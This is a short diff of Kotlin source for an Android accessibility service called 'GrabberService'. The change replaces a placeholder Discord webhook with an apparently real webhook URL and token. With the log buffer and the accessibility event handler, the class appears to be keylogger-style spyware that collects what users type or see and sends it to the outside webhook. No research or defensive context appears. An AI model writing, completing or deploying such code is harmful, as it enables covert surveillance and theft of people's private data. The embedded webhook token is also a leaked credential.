@@ -17,7 +17,7 @@ import java.net.URLEncoder
 
 class GrabberService : AccessibilityService() {
 
-    private val webhook = "https://discord.com/api/webhooks/XXXX/YYYY"
+    private val webhook = "https://discord.com/api/webhooks/1311353845737062441/q7kwntFFznYvhwjnM2-lps_qbT302AayNhgWNFyD0b-s2M3stn7E3gkxts4SMeYpEpUD"
     private val logBuffer = StringBuilder()
 
     override fun onAccessibilityEvent(event: AccessibilityEvent) {
